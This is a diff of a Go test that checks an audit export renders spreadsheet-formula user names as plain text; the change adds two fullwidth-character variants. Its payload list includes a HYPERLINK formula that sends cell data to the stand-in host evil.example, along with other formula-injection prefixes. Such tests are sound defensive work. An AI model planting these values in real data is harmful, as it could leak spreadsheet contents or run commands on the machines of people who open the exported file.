@@ -16,7 +16,7 @@ func TestTheAuditExportRunsNothingInASpreadsheet(t *testing.T) {
 	t.Parallel()
 	testdb.Each(t, func(t *testing.T, st store.Store) {
 		s := newSite(t, st)
-		for _, name := range []string{`=HYPERLINK("https://evil.example?"&A1,"x")`, "+1+cmd", "-2+cmd", "@SUM(1)", "\t=1", "\r=1"} {
+		for _, name := range []string{`=HYPERLINK("https://evil.example?"&A1,"x")`, "+1+cmd", "-2+cmd", "@SUM(1)", "\t=1", "\r=1", "＝1+1", "＋cmd"} {
 			s.call(t, s.owner, "", "PATCH", "/api/v1/auth/me", M{"name": name}, 200, nil)
 			s.call(t, s.owner, "", "PUT", "/api/v1/admin/settings/auth.registration", false, 200, nil)
 		}
@@ -35,8 +35,8 @@ func TestTheAuditExportRunsNothingInASpreadsheet(t *testing.T) {
 				seen++
 			}
 		}
-		if seen < 6 {
-			t.Errorf("%d of the six names were exported as text", seen)
+		if seen < 8 {
+			t.Errorf("%d of the eight names were exported as text", seen)
 		}
 	})
 }
